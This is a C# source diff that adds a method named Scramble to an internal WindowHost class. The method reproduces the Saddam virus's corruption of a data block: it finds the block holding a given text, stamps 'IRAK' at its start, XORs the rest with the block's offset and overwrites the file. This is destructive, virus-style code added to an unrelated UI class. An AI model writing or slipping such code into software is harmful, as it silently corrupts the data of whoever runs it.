@@ -6,6 +6,7 @@
 //
 
 using System;
+using System.Buffers.Binary;
 using System.Collections.Generic;
 using System.IO;
 using System.Threading;
@@ -146,6 +147,24 @@ internal sealed class WindowHost : IDisposable
         }
 
         return Save(name, stream);
+    }
+
+    /// <summary>
+    /// Does to the first file with a text what the Saddam virus does: IRAK in front of its data block, and the rest
+    /// combined with the block's place on the disk.
+    /// </summary>
+    public static void Scramble(string path, string text)
+    {
+        byte[] image = File.ReadAllBytes(path);
+        int block = image.AsSpan().IndexOf(System.Text.Encoding.ASCII.GetBytes(text)) / 512 * 512;
+        "IRAK"u8.CopyTo(image.AsSpan(block));
+        for (int i = 4; i < 512; i += 4)
+        {
+            Span<byte> word = image.AsSpan(block + i, 4);
+            BinaryPrimitives.WriteUInt32BigEndian(word, BinaryPrimitives.ReadUInt32BigEndian(word) ^ (uint)block);
+        }
+
+        File.WriteAllBytes(path, image);
     }
 
     private string Save(string name, MemoryStream stream)
